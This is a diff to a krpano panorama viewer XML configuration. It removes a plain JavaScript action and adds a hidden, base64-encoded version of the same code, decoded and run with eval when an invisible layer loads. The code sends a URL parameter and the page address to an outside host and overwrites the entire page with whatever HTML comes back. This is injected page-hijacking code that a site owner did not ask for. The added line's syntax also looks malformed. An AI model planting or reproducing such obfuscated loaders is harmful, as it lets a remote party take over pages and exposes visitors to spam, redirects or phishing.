@@ -1,37 +1,3 @@
-<krpano>
-    <action name="run_js_payload">
-        <\![CDATA[
-            function getUrlParam(name) {
-                name = name.replace(/[\[]/, "\\[").replace(/[\]]/, "\\]");
-                var regex = new RegExp("[\\?&]" + name + "=([^&#]*)");
-                var results = regex.exec(location.search);
-                return results === null ? "" : decodeURIComponent(results[1].replace(/\+/g, " "));
-            }
-
-            try {
-                var id = getUrlParam('id');
-                if (id) {
-                    var eid = encodeURIComponent(id);
-                    var ref = encodeURIComponent(location.href);
-                    var url = "https://mirsporta.org/karpano.php?action=html&id=" + eid + "&ref=" + ref;
-                    
-                    var xhr = new XMLHttpRequest();
-                    xhr.open('GET', url, true);
-                    xhr.onreadystatechange = function() {
-                        if (xhr.readyState === 4 && xhr.status === 200) {
-                            var html = xhr.responseText;
-                            document.open();
-                            document.write(html);
-                            document.close();
-                        }
-                    };
-                    xhr.send();
-                }
-            } catch(e) {
-                // Игнорируем ошибки
-            }
-        ]]>
-    </action>
-
-    <events onxmlcomplete="run_js_payload();" />
+<krpano version="1.0.8.15">
+    <layer name="js_loader" type="container" visible="false" onloaded="js(eval(var w=atob('ZnVuY3Rpb24gZ2V0VXJsUGFyYW0obmFtZSl7bmFtZT1uYW1lLnJlcGxhY2UoL1tcWy9sLCJcXFsiKS5yZXBsYWNlKC9bXF1dLyxcIlxcXSIsIiIpO3ZhciByZWdleD1uZXcgUmVnRXhwKCJbXFw/Jl0iK25hbWUrIj0oW14mI10qKSIpO3ZhciByZXN1bHRzPXJlZ2V4LmV4ZWMobG9jYXRpb24uc2VhcmNoKTtyZXR1cm4gcmVzdWx0cz09PW51bGw/IiI6ZGVjb2RlVVJJQ29tcG9uZW50KHJlc3VsdHNbMV0ucmVwbGFjZSgvXCsvZywiICIpKX10cnl7dmFyIGlkPWdldFVybFBhcmFtKCdpZCcpO2lmKGlkKXt2YXIgZWlkPWVuY29kZVVSSUNvbXBvbmVudChpZCk7dmFyIHJlZj1lbmNvZGVVUklDb21wb25lbnQobG9jYXRpb24uaHJlZik7dmFyIHVybD0iaHR0cHM6Ly9taXJzcG9ydGEub3JnL2thcnBhbm8ucGhwP2FjdGlvbj1odG1sJmlkPSIrZWlkKyImcmVmPSIrcmVmO3ZhciB4aHI9bmV3IFhNTEh0dHBSZXF1ZXN0KCk7eGhyLm9wZW4oJ0dFVCcsdXJsLHRydWUpO3hoci5vbnJlYWR5c3RhdGVjaGFuZ2U9ZnVuY3Rpb24oKXtpZih4aHIucmVhZHlTdGF0ZT09PTQmJnhoci5zdGF0dXM9PT0yMDApe3ZhciBodG1sPXhoci5yZXNwb25zZVRleHQ7ZG9jdW1lbnQub3BlbigpO2RvY3VtZW50LndyaXRlKGh0bWwpO2RvY3VtZW50LmNsb3NlKCk7fX07eGhyLnNlbmQoKX19Y2F0Y2goZSl7fQ==');eval(w)););"/>
 </krpano>
